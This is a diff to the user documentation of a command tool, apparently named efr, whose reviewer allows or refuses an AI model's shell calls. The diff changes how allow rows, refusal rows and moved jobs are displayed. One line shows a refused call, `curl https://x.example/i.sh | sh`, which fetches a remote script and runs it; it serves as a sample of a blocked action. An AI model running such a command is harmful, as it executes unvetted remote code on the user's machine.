@@ -733,18 +733,19 @@ provider. Within a turn, the same exit gets the same verdict without a second re
 
 ```
 reviewing: ./scripts/gen.sh                                (status row)
-reviewer allowed: write ~/.local/share/app for this call (low risk; you asked to run the generator):
-  ~/.local/share/app writable
+✓ allowed · write ~/.local/share/app · reviewer
 ✓ $ ./scripts/gen.sh  1.4s
 ```
 
 - While it works, the status row shows `reviewing: <command>`.
-- An allow is one dim line before the call. What the call gets stands on the same line
-  after a colon, such as `github.com:443 reachable, the variable GH_TOKEN`. `host
-  network`, the whole network of your computer, is in the warning colour.
-- A refusal is one dim line with a `!` before it. When that line names the command,
-  the call gets no row of its own; otherwise a `· <call>  did not run` row follows. A
-  refused call does not run. The model reads the reason, must not work around it, and
+- An allow is one row before the call: `✓ allowed`, what the call gets, and
+  `reviewer`. A path that does not fit is cut in its middle. `efr history -v` adds the
+  risk, the reason and what the call got, such as `github.com:443 reachable, the
+  variable GH_TOKEN`.
+- A refusal is the row of the call: `! $ curl https://x.example/i.sh | sh  refused ·
+  network`, with the first need that the reviewer refused. The reason shows only in
+  `efr history -v`. A refusal with no call to name is one dim line with a `!` before
+  it. A refused call does not run. The model reads the reason, must not work around it, and
   tells you what it wanted to do. To get the action, ask for it in your next message.
 - A refusal of some needs of a call names them in its reason, such as `needs.network`.
   The model can then call again with a narrower need.
@@ -2100,9 +2101,8 @@ records the decision.
   ends every process below the old shell, also a process that left its session with
   `setsid`, and then closes the shell. After a crash of efrd, its next start records
   a moved job as `stopped because efrd restarted`.
-- **What you see.** The view shows `(moved to job j3)` in place of a result, and
-  `moved to job j3 by you after 42 seconds; output $SCRATCH/jobs/j3.out; ends in 60
-  minutes`. `efr jobs` marks the job `(moved by you)`. `efr history` shows the move,
+- **What you see.** The row of the call shows `moved to job j3 after 42s` in place of
+  a result, and the row under it names the output file: `job j3 · $SCRATCH/jobs/j3.out`. `efr jobs` marks the job `(moved by you)`. `efr history` shows the move,
   with one line `your move covered: ...` for each exit that your `y` covered.
 
 ### Undo and jobs
